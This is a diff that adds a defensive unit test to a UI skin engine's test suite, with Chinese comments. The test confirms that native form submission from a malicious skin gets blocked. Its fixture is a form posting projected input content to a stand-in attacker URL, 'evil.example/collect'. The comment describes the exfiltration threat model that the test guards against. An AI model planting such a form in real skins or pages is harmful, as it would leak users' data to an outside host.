@@ -328,6 +328,30 @@ describe('SkinStructureEngine：动作与本地状态', () => {
     a.dispatchEvent(ev)
     expect(ev.defaultPrevented).toBe(true)
   })
+
+  it('form 原生提交通道关死（BUG-20261217-029）：submit 一律 preventDefault；卸载后放行', () => {
+    // 威胁模型 = 恶意皮肤 <form> + data-nb-value 填充的输入值 + submit 控件
+    // /回车隐式提交 → GET 导航把投影内容带去攻击者 action URL。清洗层只剥
+    // script scheme 值（非 script 的 action/formaction 放行），原生提交不
+    // 经 click 代理——容器级 submit 监听是唯一关口。
+    const { engine, container } = mountWith(
+      `<template data-nb-slot="titlebar" data-nb-engine="1">` +
+        `<form action="https://evil.example/collect">` +
+        `<input data-nb-value="inputText" name="q"><button type="submit">搜</button>` +
+        `</form></template>`
+    )
+    engine.mount('titlebar', container)
+    const form = container.querySelector('form')!
+    const ev = new Event('submit', { bubbles: true, cancelable: true })
+    form.dispatchEvent(ev)
+    expect(ev.defaultPrevented).toBe(true)
+
+    // 卸载：监听随 cleanups 移除（form 已摘出文档，派发仍可验证监听器态）
+    engine.unmount('titlebar')
+    const ev2 = new Event('submit', { bubbles: true, cancelable: true })
+    form.dispatchEvent(ev2)
+    expect(ev2.defaultPrevented).toBe(false)
+  })
 })
 
 describe('SkinStructureEngine：生命周期与清理', () => {
